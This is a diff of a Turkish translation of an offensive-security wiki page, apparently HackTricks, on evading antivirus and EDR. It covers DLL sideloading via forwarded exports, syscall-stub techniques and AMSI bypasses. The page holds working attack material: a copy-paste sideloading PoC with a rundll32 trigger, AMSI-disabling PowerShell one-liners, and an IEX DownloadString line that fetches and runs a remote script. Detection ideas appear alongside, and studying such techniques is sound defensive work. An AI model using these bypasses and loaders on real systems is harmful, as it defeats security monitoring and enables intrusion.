-- `TargetDll` bir KnownDLL değilse, forward çözümlemesini yapan modülün dizinini de içeren normal DLL arama sırası kullanılır.
+- `TargetDll` bir KnownDLL ise, korumalı KnownDLLs ad alanından sağlanır (ör. ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
+- `TargetDll` bir KnownDLL değilse, yönlendirmeyi çözen modülün dizinini de içeren normal DLL arama sırası kullanılır.
 
-Bu, dolaylı bir sideloading primitive'i sağlar: işlevi KnownDLL olmayan bir modül adına yönlendirilen bir signed DLL bulun, ardından bu signed DLL ile saldırganın kontrolündeki ve yönlendirilen hedef modülle tamamen aynı adı taşıyan bir DLL'yi aynı dizine yerleştirin. Yönlendirilen dışa aktarılmış işlev çağrıldığında loader yönlendirmeyi çözümler ve aynı dizinden sizin DLL'nizi yükleyerek DllMain'inizi çalıştırır.<sup>[[13]](#references)</sup>
+Bu, dolaylı bir sideloading yöntemi sağlar: dışa aktardığı bir işlevi KnownDLL olmayan bir modül adına yönlendiren imzalı bir DLL bulun ve ardından bu imzalı DLL'i, saldırganın denetimindeki, yönlendirilen hedef modülle tam olarak aynı ada sahip bir DLL ile aynı dizine yerleştirin. Yönlendirilen dışa aktarım çağrıldığında, yükleyici yönlendirmeyi çözümler ve DLL'inizi aynı dizinden yükleyerek DllMain'inizi çalıştırır.<sup>[[13]](#references)</sup>
 
 Windows 11'de gözlemlenen örnek:
 
@@ -195,14 +195,14 @@ Windows 11'de gözlemlenen örnek:
 keyiso.dll KeyIsoSetAuditingInterface -> NCRYPTPROV.SetAuditingInterface
 ```
 
-`NCRYPTPROV.dll` bir KnownDLL değildir, bu nedenle normal arama sırasına göre çözümlenir.
+`NCRYPTPROV.dll` bir KnownDLL değildir; bu nedenle normal arama sırasına göre çözümlenir.
 
-PoC (kopyala-yapıştır):
-1) İmzalı sistem DLL'sini yazılabilir bir klasöre kopyalayın.
+PoC (kopyalayıp yapıştırın):
+1) İmzalı sistem DLL'ini yazılabilir bir klasöre kopyalayın.
 ```
 copy C:\Windows\System32\keyiso.dll C:\test\
 ```
-2) Aynı klasöre kötü amaçlı bir `NCRYPTPROV.dll` bırakın. Kod yürütmeyi sağlamak için minimal bir DllMain yeterlidir; DllMain'i tetiklemek için yönlendirilen işlevi uygulamanız gerekmez.
+2) Aynı klasöre kötü amaçlı bir `NCRYPTPROV.dll` bırakın. Kod çalıştırmak için basit bir DllMain yeterlidir; DllMain'i tetiklemek üzere yönlendirilen işlevi uygulamanız gerekmez.
 ```c
 // x64: x86_64-w64-mingw32-gcc -shared -o NCRYPTPROV.dll ncryptprov.c
 #include <windows.h>
@@ -214,36 +214,36 @@ BOOL WINAPI DllMain(HINSTANCE hinst, DWORD reason, LPVOID reserved){
     return TRUE;
 }
 ```
-3) İletimi imzalı bir LOLBin ile tetikleyin:
+3) İleri yönlendirmeyi imzalı bir LOLBin ile tetikleyin:
 ```
 rundll32.exe C:\test\keyiso.dll, KeyIsoSetAuditingInterface
 ```
 
 Gözlemlenen davranış:
-- rundll32 (signed), side-by-side `keyiso.dll` dosyasını (signed) yükler
-- `KeyIsoSetAuditingInterface` çözümlenirken loader, `NCRYPTPROV.SetAuditingInterface` yönlendirmesini izler
-- Loader daha sonra `C:\test` konumundaki `NCRYPTPROV.dll` dosyasını yükler ve `DllMain` işlevini çalıştırır
-- `SetAuditingInterface` uygulanmamışsa, "missing API" hatası ancak `DllMain` zaten çalıştıktan sonra alınır
+- rundll32 (imzalı), yan yana bulunan `keyiso.dll` dosyasını (imzalı) yükler
+- `KeyIsoSetAuditingInterface` çözümlenirken yükleyici, yönlendirmeyi izleyerek `NCRYPTPROV.SetAuditingInterface` hedefine gider
+- Ardından yükleyici, `C:\test` konumundan `NCRYPTPROV.dll` dosyasını yükler ve `DllMain` işlevini çalıştırır
+- `SetAuditingInterface` uygulanmamışsa, "eksik API" hatasını ancak `DllMain` zaten çalıştıktan sonra alırsınız
 
-Hunting ipuçları:
-- Hedef modülün KnownDLL olmadığı forwarded exports öğelerine odaklanın. KnownDLLs, `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs` altında listelenir.
-- Forwarded exports öğelerini şu tür araçlarla listeleyebilirsiniz:
+Avlanma ipuçları:
+- Hedef modülün KnownDLL olmadığı yönlendirilmiş dışa aktarımlara odaklanın. KnownDLL'ler şurada listelenir: `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`.
+- Yönlendirilmiş dışa aktarımları şu araçları kullanarak listeleyebilirsiniz:
 ```
 dumpbin /exports C:\Windows\System32\keyiso.dll
 # forwarders appear with a forwarder string e.g., NCRYPTPROV.SetAuditingInterface
 ```
-- Adayları aramak için Windows 11 forwarder envanterine bakın: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
+- Adayları aramak için Windows 11 yönlendirici envanterine bakın: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
 
-Tespit/savunma önerileri:
-- LOLBins'in (örn. rundll32.exe) sistem dışı yollardan imzalı DLL'ler yüklemesini ve ardından aynı dizinden aynı temel ada sahip KnownDLLs olmayan DLL'leri yüklemesini izleyin
+Tespit/savunma fikirleri:
+- LOLBin'lerin (ör. rundll32.exe) sistem dışı yollardan imzalı DLL'ler yüklemesini ve ardından aynı temel ada sahip KnownDLL olmayan dosyaları bu dizinden yüklemesini izleyin
 - Şu tür işlem/modül zincirleri için uyarı oluşturun: `rundll32.exe` → sistem dışı `keyiso.dll` → kullanıcı tarafından yazılabilir yollar altındaki `NCRYPTPROV.dll`
-- Kod bütünlüğü ilkelerini (WDAC/AppLocker) zorunlu kılın ve uygulama dizinlerinde yazma+yürütme izinlerini engelleyin
+- Kod bütünlüğü ilkelerini (WDAC/AppLocker) zorunlu kılın ve uygulama dizinlerinde yazma+çalıştırma izinlerini engelleyin
 
-## [**Freeze**](https://github.com/optiv/Freeze)
+## <span class="translation-source-anchor" id="freeze"></span>[**Dondur**](https://github.com/optiv/Freeze)
 
-`Freeze, askıya alınmış işlemler, doğrudan syscall'lar ve alternatif yürütme yöntemleri kullanarak EDR'ları bypass etmeye yönelik bir payload araç setidir`
+`Freeze is a payload toolkit for bypassing EDRs using suspended processes, direct syscalls, and alternative execution methods`
 
-Freeze'i shellcode'unuzu gizli bir şekilde yüklemek ve çalıştırmak için kullanabilirsiniz.
+Shellcode'unuzu gizli bir şekilde yükleyip çalıştırmak için Freeze'i kullanabilirsiniz.
 
 ```
 Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freeze.git && cd Freeze && go build Freeze.go)
@@ -255,22 +255,22 @@ Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freez
 <figure><img src="../images/freeze_demo_hacktricks.gif" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Evasion, kedi-fare oyunundan ibarettir; bugün işe yarayan bir şey yarın tespit edilebilir. Bu yüzden hiçbir zaman yalnızca tek bir araca güvenmeyin ve mümkünse birden fazla evasion tekniğini zincirlemeyi deneyin.
+> Kaçınma, kedi-fare oyunundan ibarettir; bugün işe yarayan yarın tespit edilebilir. Bu nedenle asla tek bir araca güvenmeyin ve mümkünse birden fazla kaçınma tekniğini zincirleme kullanmayı deneyin.
 
-## Direct/Indirect Syscalls ve SSN Çözümleme (SysWhispers4)
+## <span class="translation-source-anchor" id="directindirect-syscalls-ve-ssn-çözümleme-syswhispers4"></span><span class="translation-source-anchor" id="directindirect-syscalls--ssn-resolution-syswhispers4"></span>Doğrudan/Dolaylı Sistem Çağrıları ve SSN Çözümleme (SysWhispers4)
 
-EDR’ler, genellikle `ntdll.dll` syscall stub’larına **user-mode inline hook** yerleştirir. Bu hook’ları atlatmak için doğru **SSN**’yi (System Service Number) yükleyen ve hook’lanmış export giriş noktasını çalıştırmadan kernel mode’a geçiş yapan **direct** veya **indirect** syscall stub’ları oluşturabilirsiniz.<sup>[[32]](#references)</sup>
+EDR'ler genellikle `ntdll.dll` sistem çağrısı taslaklarına **kullanıcı modu satır içi kancaları** yerleştirir. Bu kancaları atlatmak için doğru **SSN** 'yi (Sistem Hizmet Numarası) yükleyen ve kancalanmış dışa aktarma giriş noktasını çalıştırmadan çekirdek moduna geçiş yapan **doğrudan** veya **dolaylı** sistem çağrısı taslakları oluşturabilirsiniz.<sup>[[32]](#references)</sup>
 
 **Çağırma seçenekleri:**
-- **Direct (embedded)**: Oluşturulan stub’a bir `syscall`/`sysenter`/`SVC #0` talimatı ekler (`ntdll` export’una uğramaz).
-- **Indirect**: Kernel geçişinin `ntdll` kaynaklı görünmesi için `ntdll` içindeki mevcut bir `syscall` gadget’ına atlar (heuristic evasion için kullanışlıdır); **randomized indirect**, her çağrıda bir havuzdan gadget seçer.
-- **Egg-hunt**: Diskte statik `0F 05` opcode dizisini gömmekten kaçınır; syscall dizisini çalışma zamanında çözümler.
+- **Doğrudan (gömülü)**: Oluşturulan taslağa bir `syscall`/`sysenter`/`SVC #0` yönergesi ekleyin (`ntdll` dışa aktarımına uğramaz).
+- **Dolaylı**: Çekirdek geçişinin `ntdll`'den kaynaklanıyor gibi görünmesi için `ntdll` içindeki mevcut bir `syscall` aracına atlayın (sezgisel tespitlerden kaçınmak için kullanışlıdır); **rastgeleleştirilmiş dolaylı** yöntem, her çağrı için bir havuzdan araç seçer.
+- **Egg-hunt**: Statik `0F 05` işlem kodu dizisini diske gömmekten kaçının; sistem çağrısı dizisini çalışma zamanında çözümleyin.
 
-**Hook’lara dayanıklı SSN çözümleme stratejileri:**
-- **FreshyCalls (VA sort)**: Stub baytlarını okumak yerine syscall stub’larını sanal adreslerine göre sıralayarak SSN’leri çıkarır.
-- **SyscallsFromDisk**: Temiz bir `\KnownDlls\ntdll.dll` eşler, `.text` bölümünden SSN’leri okur ve ardından eşlemeyi kaldırır (bellek içindeki tüm hook’ları atlatır).
-- **RecycledGate**: VA’ya göre sıralama ile SSN çıkarımını, stub temiz olduğunda opcode doğrulamayla birleştirir; hook tespit edilirse VA çıkarımına geri döner.
-- **HW Breakpoint**: `syscall` talimatında DR0 ayarlar ve hook’lanmış baytları ayrıştırmadan, çalışma zamanında SSN’yi `EAX`’ten yakalamak için bir VEH kullanır.
+**Kancaya dayanıklı SSN çözümleme stratejileri:**
+- **FreshyCalls (VA sıralaması)**: syscall saplamalarını baytlarını okumak yerine sanal adreslerine göre sıralayarak SSN'leri çıkarır.
+- **SyscallsFromDisk**: temiz bir `\KnownDlls\ntdll.dll` eşler, SSN'leri `.text` bölümünden okur, ardından eşlemeyi kaldırır (bellekteki tüm kancaları atlar).
+- **RecycledGate**: VA sıralamasına dayalı SSN çıkarımını, saplama temiz olduğunda opcode doğrulamasıyla birleştirir; kancalıysa VA çıkarımına geri döner.
+- **HW Breakpoint**: `syscall` komutuna DR0 ayarlar ve kancalı baytları ayrıştırmadan çalışma zamanında `EAX`'ten SSN'yi yakalamak için bir VEH kullanır.
 
 SysWhispers4 kullanım örneği:
 ```bash
@@ -284,65 +284,65 @@ python syswhispers.py --preset injection --method indirect --resolve from_disk -
 python syswhispers.py --functions NtAllocateVirtualMemory,NtCreateThreadEx --resolve hw_breakpoint
 ```
 
-Clean x64 `ntdll` syscall export’larını SSN için ayrıştırırken hem `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) dizisini hem de önünde `F3 0F 1E FA` (`endbr64`) bulunan aynı diziyi kabul edin. İkincisi, CET önekli bir stub’dır: SSN’nin her zaman sabit bir offset’te olduğunu varsayan bir ayrıştırıcı bunu gözden kaçırır. Indirect-syscall başlatması başarısız olursa ve loader `GetProcAddress` kullanımına geri dönerse, bu export’lar üzerinden yapılan çağrılar yeniden user-mode hook’larla karşılaşabilir.<sup>[[54]](#references)</sup>
+Temiz x64 `ntdll` syscall dışa aktarımlarını SSN için ayrıştırırken hem `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) dizisine hem de önünde `F3 0F 1E FA` (`endbr64`) bulunan aynı diziye izin verin. İkincisi CET önekli bir saplamadır: SSN'nin her zaman sabit bir uzaklıkta olduğunu varsayan bir ayrıştırıcı bunu gözden kaçırır. Dolaylı syscall başlatması başarısız olur ve yükleyici `GetProcAddress`'e geri dönerse, bu dışa aktarımlar üzerinden yapılan çağrılar kullanıcı kipindeki kancalarla yeniden karşılaşabilir.<sup>[[54]](#references)</sup>
 
-### `tprtdll.dll` içindeki alternatif syscall export’ları
+### <span class="translation-source-anchor" id="tprtdlldll-içindeki-alternatif-syscall-exportları"></span><span class="translation-source-anchor" id="alternate-syscall-exports-in-tprtdlldll"></span>`tprtdll.dll` içindeki alternatif syscall dışa aktarımları
 
-Proje, `tprtdll.dll` dosyasının Microsoft tarafından imzalanmış bir DLL olduğunu ve Windows 11 build 26100 ve sonraki sürümlerde `C:\Windows\System32\` konumunda bulunduğunu bildiriyor. Bu dosyanın kod adresleri `ntdll.dll` dosyasındakilerden ayrıdır; dolayısıyla yalnızca bir `ntdll` syscall entrypoint’ini yamalayan bir hook, karşılık gelen `tprtdll` stub’ını yamalamaz. Yukarıdaki SSN çözümleme yöntemlerinden farklı olarak bu yaklaşım, `tprtdll.dll` dosyasını yükler ve kullanılabilir bir `Nt*` veya `Zw*` export’unu doğrudan `GetProcAddress` üzerinden çağırır. DLL’nin ve gerekli export’ların mevcut olduğunu doğrulayın ve uygun NT function prototype’larını kullanın.<sup>[[55]](#references)</sup>
+Proje, `tprtdll.dll`'nin Windows 11 derleme 26100 ve sonraki sürümlerde `C:\Windows\System32\` konumunda bulunan, Microsoft tarafından imzalanmış bir DLL olduğunu bildiriyor. `ntdll.dll`'den farklı kod adreslerine sahiptir; bu nedenle yalnızca bir `ntdll` syscall giriş noktasını yamalayan bir kanca, eşleşen `tprtdll` saplamasını yamalamaz. Yukarıdaki SSN çözümleme yöntemlerinden farklı olarak bu yaklaşım, `tprtdll.dll`'yi yükler ve mevcut bir `Nt*` veya `Zw*` dışa aktarımını doğrudan `GetProcAddress` üzerinden çağırır. DLL'nin ve gerekli dışa aktarımların mevcut olduğunu doğrulayın ve uygun NT işlev prototiplerini kullanın.<sup>[[55]](#references)</sup>
 
-Self-injection PoC’si, RW bellek ayırmak için `tprtdll!NtAllocateVirtualMemoryEx` kullanır, baytları `memcpy` ile kopyalar, bölgeyi `tprtdll!ZwProtectVirtualMemory` ile RX olarak ayarlar ve `tprtdll!RtlCreateUserThread` ile bir thread başlatır.<sup>[[56]](#references)</sup> Cross-process varyantı, erişilebilir bir hedef process handle gerektirir ve kopyalama için `WriteProcessMemory` kullanır.<sup>[[57]](#references)</sup> Projenin export envanterinde `NtOpenProcess`, `NtWriteVirtualMemory` ve `NtCreateThreadEx` bulunmadığından, her injection işlemi alternatif bir export kullanamaz.<sup>[[55]](#references)</sup>
+Kendine enjeksiyon PoC'si, RW belleği ayırmak için `tprtdll!NtAllocateVirtualMemoryEx` kullanır, baytları `memcpy` ile kopyalar, bölgeyi `tprtdll!ZwProtectVirtualMemory` ile RX'e çevirir, ve `tprtdll!RtlCreateUserThread` ile bir iş parçacığı başlatır.<sup>[[56]](#references)</sup> Çapraz işlem varyantında erişilebilir bir hedef işlem tutamacı gerekir ve kopyalama için `WriteProcessMemory` kullanılır.<sup>[[57]](#references)</sup> Projenin dışa aktarım envanterinde `NtOpenProcess`, `NtWriteVirtualMemory` ve `NtCreateThreadEx` bulunmadığından, her enjeksiyon işlemi alternatif bir dışa aktarımı kullanamaz.<sup>[[55]](#references)</sup>
 
-PoC, `RtlCreateUserThread` fonksiyonunun doğrudan bir syscall stub’ı olduğunu veya export `tprtdll` üzerinden çözümlendiği için bu fonksiyonun dahili çağrılarının `ntdll` hook’larından kaçındığını göstermiyor.<sup>[[56]](#references)</sup> Cross-process örneği ayrıca injector’da çözümlenen `WinExec` ve `ExitThread` adreslerini içeriyor; örneğin payload’ının çalışması için bu adreslerin hedefte geçerli olması gerekir.<sup>[[57]](#references)</sup>
+PoC, dışa aktarım `tprtdll`'den çözümlendi diye `RtlCreateUserThread`'in doğrudan bir syscall saplaması olduğunu veya dahili çağrılarının `ntdll` kancalarından kaçındığını kanıtlamaz.<sup>[[56]](#references)</sup> Çapraz işlem örneği ayrıca, enjektörde çözümlenen `WinExec` ve `ExitThread` adreslerini içerir; örnekteki yükün çalışması için bu adreslerin hedefte geçerli olması gerekir.<sup>[[57]](#references)</sup>
 
-Bu yöntem yalnızca ilgili `ntdll` export’larıyla sınırlı hook’ları atlatır; syscall’ları kernel-level monitoring’den gizlemez.<sup>[[55]](#references)</sup> Bunun yerine remote write işlemlerinden ve yeni thread’lerden kaçınan bir injection yöntemi için bkz. [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+Bu yalnızca ilgili `ntdll` dışa aktarımlarıyla sınırlı kancaları atlar; syscall'ları çekirdek düzeyindeki izlemeden gizlemez.<sup>[[55]](#references)</sup> Bunun yerine uzak belleğe yazma ve yeni iş parçacıkları oluşturmaktan kaçınan bir enjeksiyon yöntemi için [İş Parçacığı Adlandırma ve Bekleyen İş Parçacığını Ele Geçirme](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md) konusuna bakın.
 
-## AMSI (Anti-Malware Scan Interface)
+## <span class="translation-source-anchor" id="amsi-anti-malware-scan-interface"></span>AMSI (Kötü Amaçlı Yazılımlara Karşı Tarama Arayüzü)
 
-AMSI, "[fileless malware](https://en.wikipedia.org/wiki/Fileless_malware)" tehdidini önlemek için oluşturuldu. Başlangıçta AV’ler yalnızca **diskteki dosyaları** tarayabiliyordu; dolayısıyla payload’ları bir şekilde **doğrudan bellekte** çalıştırabilirseniz, yeterli görünürlüğe sahip olmadıkları için AV’ler bunu önlemek adına hiçbir şey yapamıyordu.
+AMSI, “[dosyasız kötü amaçlı yazılımları](https://en.wikipedia.org/wiki/Fileless_malware)” önlemek için oluşturuldu. Başlangıçta AV'ler yalnızca **diskteki dosyaları** tarayabiliyordu; dolayısıyla yükleri bir şekilde **doğrudan bellekte** çalıştırabilirseniz, yeterli görünürlüğe sahip olmadıklarından AV'ler bunu önlemek için hiçbir şey yapamıyordu.
 
-AMSI özelliği, Windows’un şu bileşenlerine entegre edilmiştir:
+AMSI özelliği, Windows'un şu bileşenlerine entegre edilmiştir.
 
-- User Account Control veya UAC (EXE, COM, MSI ya da ActiveX kurulumunun yükseltilmesi)
-- PowerShell (script’ler, etkileşimli kullanım ve dinamik kod değerlendirmesi)
+- Kullanıcı Hesabı Denetimi veya UAC (EXE, COM, MSI ya da ActiveX kurulumunun yükseltilmesi)
+- PowerShell (betikler, etkileşimli kullanım ve dinamik kod değerlendirmesi)
 - Windows Script Host (wscript.exe ve cscript.exe)
 - JavaScript ve VBScript
 - Office VBA makroları
 
-Antivirus çözümlerinin script içeriğini şifrelenmemiş ve gizlenmemiş biçimde sunarak script davranışını incelemesine olanak tanır.
+Antivirüs çözümlerinin betik içeriklerini şifrelenmemiş ve gizlenmemiş biçimde sunarak betik davranışını incelemesine olanak tanır.
 
-`IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` komutunu çalıştırmak, Windows Defender’da aşağıdaki uyarıya neden olur.
+`IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` çalıştırıldığında Windows Defender'da aşağıdaki uyarı görüntülenir.
 
 <figure><img src="../images/image (1135).png" alt=""><figcaption></figcaption></figure>
 
-Başına `amsi:` ve ardından script’in çalıştığı executable’ın yolunu eklediğine dikkat edin; bu örnekte powershell.exe
+Önce `amsi:` önekini, ardından betiğin çalıştığı yürütülebilir dosyanın yolunu eklediğine dikkat edin; bu örnekte bu dosya powershell.exe'dir.
 
-Diske hiçbir dosya bırakmadık, ancak AMSI nedeniyle yine de bellekteyken yakalandık.
+Diske hiçbir dosya bırakmadık ama yine de AMSI yüzünden bellek içinde yakalandık.
 
-Ayrıca **.NET 4.8** sürümünden itibaren C# kodu da AMSI üzerinden çalıştırılır. Bu, bellekte çalıştırma için kullanılan `Assembly.Load(byte[])` yöntemini de etkiler. Bu nedenle, AMSI’den kaçınmak istiyorsanız bellekte çalıştırma için daha eski .NET sürümlerini (4.7.2 veya öncesi gibi) kullanmanız önerilir.
+Ayrıca, **.NET 4.8** sürümünden itibaren C# kodu da AMSI üzerinden çalıştırılır. Bu, bellek içi yürütmeyi yüklemek için kullanılan `Assembly.Load(byte[])` yöntemini bile etkiler. Bu nedenle, AMSI'den kaçınmak istiyorsanız bellek içi yürütme için daha eski .NET sürümlerini (ör. 4.7.2 veya öncesi) kullanmanız önerilir.
 
-AMSI’yi atlatmanın birkaç yolu vardır:
+AMSI'yi aşmanın birkaç yolu vardır:
 
-- **Obfuscation**
+- **Gizleme**
 
-AMSI çoğunlukla statik tespit yöntemleri kullandığından, yüklemeye çalıştığınız script’leri değiştirmek tespitten kaçınmak için iyi bir yöntem olabilir.
+AMSI çoğunlukla statik tespit yöntemleri kullandığından, yüklemeye çalıştığınız betikleri değiştirmek tespitten kaçınmanın iyi bir yolu olabilir.
 
-Ancak AMSI, birden fazla katmanı olsa bile script’lerin obfuscation’ını çözebilir; dolayısıyla nasıl yapıldığına bağlı olarak obfuscation kötü bir seçenek olabilir. Bu da tespitten kaçınmayı o kadar kolay olmaktan çıkarır. Yine de bazen birkaç değişken adını değiştirmeniz yeterli olur; bu, bir şeyin ne ölçüde işaretlendiğine bağlıdır.
+Ancak AMSI, betikleri birden çok katmanlı olsalar bile gizlemeyi kaldırabilir; bu nedenle, uygulanış biçimine bağlı olarak gizleme kötü bir seçenek olabilir. Bu da tespitten kaçınmayı pek kolaylaştırmaz. Yine de bazen birkaç değişken adını değiştirmeniz yeterli olur; yani sonuç, bir şeyin ne ölçüde işaretlendiğine bağlıdır.
 
-- **AMSI Bypass**
+- **AMSI'yi Atlatma**
 
-AMSI, powershell (ayrıca cscript.exe, wscript.exe vb.) process’ine bir DLL yüklenerek uygulandığından, ayrıcalıksız bir kullanıcı olarak çalışırken bile bu DLL’yi kolayca kurcalamak mümkündür. AMSI uygulamasındaki bu kusur nedeniyle araştırmacılar, AMSI taramasından kaçınmak için birçok yöntem bulmuştur.
+AMSI, bir DLL'yi PowerShell (ayrıca cscript.exe, wscript.exe vb.) işlemine yükleyerek uygulandığından, ayrıcalıksız bir kullanıcı olarak çalışırken bile kolayca kurcalanabilir. AMSI uygulamasındaki bu kusur nedeniyle araştırmacılar, AMSI taramasından kaçınmanın birçok yolunu bulmuştur.
 
-**Hata Zorlamak**
+**Hataya Zorlama**
 
-AMSI başlatmasının başarısız olmasını zorlamak (`amsiInitFailed`), geçerli process için tarama başlatılmamasına neden olur. Bu yöntem ilk olarak [Matt Graeber](https://twitter.com/mattifestation) tarafından açıklandı ve Microsoft, yaygın kullanımını önlemek için bir signature geliştirdi.
+AMSI başlatmasını başarısız olmaya zorlamak (amsiInitFailed), geçerli işlem için tarama başlatılmamasına neden olur. Bu yöntem ilk olarak [Matt Graeber](https://twitter.com/mattifestation) tarafından açıklandı ve Microsoft, yaygın kullanımını önlemek için bir imza geliştirdi.
 
 ```bash
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
 ```
 
-AMSI'yi mevcut PowerShell süreci için kullanılamaz hale getirmek tek satırlık bir PowerShell kodu gerektirdi. Elbette bu satır AMSI tarafından tespit edildiğinden, bu tekniği kullanmak için bazı değişiklikler yapmak gerekiyor.
+AMSI'yi geçerli PowerShell işlemi için kullanılamaz hâle getirmek tek satır PowerShell kodu gerektirdi. Elbette bu satırın kendisi de AMSI tarafından işaretlendi; dolayısıyla bu tekniği kullanmak için bazı değişiklikler yapmak gerekiyor.
 
-İşte bu [Github Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db) içinden aldığım değiştirilmiş bir AMSI bypass.
+İşte bu [Github Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db)'ten aldığım, değiştirilmiş bir AMSI atlatma yöntemi.
 
 ```bash
 Try{#Ams1 bypass technic nº 2
@@ -358,28 +358,28 @@ Try{#Ams1 bypass technic nº 2
    }Catch{Throw $_}
 ```
 
-Aklında bulundur: Bu gönderi yayımlandığında muhtemelen işaretlenecek. Bu yüzden amacın tespit edilmemekse herhangi bir kod yayımlamamalısın.
+Bu gönderi yayımlandığında bunun muhtemelen işaretleneceğini unutmayın; bu nedenle tespit edilmeden kalmayı planlıyorsanız hiçbir kod yayımlamamalısınız.
 
-**Memory Patching**
+**Bellek Yamasını Değiştirme**
 
-Bu teknik ilk olarak [@RastaMouse](https://twitter.com/_RastaMouse/) tarafından keşfedildi. Kullanıcı tarafından sağlanan girdiyi taramaktan sorumlu olan amsi.dll içindeki "AmsiScanBuffer" işlevinin adresini bulmayı ve bu işlevin üzerine E_INVALIDARG kodunu döndürecek talimatlar yazmayı içerir. Bu şekilde, gerçek taramanın sonucu 0 döner ve bu da temiz sonuç olarak yorumlanır.
+İlk olarak [@RastaMouse](https://twitter.com/_RastaMouse/) tarafından keşfedilen bu teknik, amsi.dll içindeki "AmsiScanBuffer" işlevinin (kullanıcı tarafından sağlanan girdiyi taramaktan sorumlu) adresini bulmayı ve işlevin E_INVALIDARG kodunu döndürmesini sağlayacak yönergelerle üzerine yazmayı içerir. Böylece gerçek taramanın sonucu 0 olur ve bu da temiz sonuç olarak yorumlanır.
 
 > [!TIP]
-> Daha ayrıntılı bir açıklama için lütfen [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) sayfasını okuyun.
+> Daha ayrıntılı bir açıklama için lütfen [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) bölümünü okuyun.
 
-AMSI'yi powershell ile bypass etmek için kullanılan başka birçok teknik de var. Daha fazla bilgi edinmek için [**bu sayfaya**](basic-powershell-for-pentesters/index.html#amsi-bypass) ve [**bu repo'ya**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) göz atın.
+PowerShell ile AMSI'yi atlamak için kullanılan başka birçok teknik de vardır; daha fazla bilgi edinmek için [**bu sayfaya**](basic-powershell-for-pentesters/index.html#amsi-bypass) ve [**bu depoya**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) göz atın.
 
-### `AmsiScanBuffer` patching yerine AMSI COM tarama işaretçisini yönlendirme
+### <span class="translation-source-anchor" id="amsiscanbuffer-patching-yerine-amsi-com-tarama-işaretçisini-yönlendirme"></span><span class="translation-source-anchor" id="amsi-com-scan-pointer-redirection-instead-of-amsiscanbuffer-patching"></span>`AmsiScanBuffer` yaması yerine AMSI COM tarama işaretçisi yönlendirmesi
 
-Bir başka süreç-yerel bypass yöntemi, `AmsiScanBuffer` giriş noktasını olduğu gibi bırakır. Bildirilen 64-bit .NET loader'da, CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec` kullanılarak bir AMSI COM nesnesi oluşturulur; `Marshal.GetIUnknownForObject()` arayüz işaretçisini verir ve `0x18` ofsetindeki vtable yuvası tarama çağrısının hedefi olarak kullanılır. Loader, `Console.Clear()` için yerel bir işaretçiye küçük bir x64 stub yazar, `VirtualProtect()` altında bu vtable girdisini stub olarak değiştirir, ardından özgün sayfa korumasını geri yükler. Hem 64-bit işaretçi genişliği hem de beklenen COM düzeni ön koşuldur; bu, rastgele AMSI arayüzleri veya derlemeleri için kullanılabilecek genel bir ofset değildir. Daha önce gözlemlenen aşamalar [imzalı AppDomainManager sidecar yüklemesi](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) ve [RESX deserialization](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml) aşamalarıdır.<sup>[[51]](#references)</sup>
+Başka bir süreç içi atlatma yöntemi, `AmsiScanBuffer` giriş noktasına dokunmaz. Bildirilen 64 bit .NET yükleyicisinde, CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec` kullanılarak bir AMSI COM nesnesi oluşturulur; `Marshal.GetIUnknownForObject()` arayüz işaretçisini verir ve `0x18` ofsetindeki vtable yuvası tarama çağrısı hedefi olarak kullanılır. Yükleyici, `Console.Clear()` için yerel işaretçiye küçük bir x64 saplaması yazar, `VirtualProtect()` altında bu vtable girdisini saplamaya yönlendirir ve ardından özgün sayfa korumasını geri yükler. Hem 64 bit işaretçi genişliği hem de beklenen COM yerleşimi ön koşuldur; bu, rastgele AMSI arayüzleri veya derlemeleri için genel bir ofset değildir. Daha önce gözlemlenen aşamalar [imzalı AppDomainManager yan yükleyici yüklemesi](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) ve [RESX serileştirmesinin kaldırılması](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml).<sup>[[51]](#references)</sup>
 
-Gözlemlenen stub baytları `41 C7 00 01 00 00 00 33 C0 C3` şeklindedir: `r8` içindeki sonuç işaretçisine **1** yazar ve `eax` içinde **0** döndürür. Dolayısıyla tarama sonucunun `AMSI_RESULT_CLEAN` (0) olduğu yönündeki bildirilen iddia, `S_OK` dönüş değerini çıktı enum değeriyle karıştırır. Belgelenen `AMSI_RESULT` sıralamasında **1**, `AMSI_RESULT_NOT_DETECTED` değeridir; yine de algılama eşiğinin altındadır.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
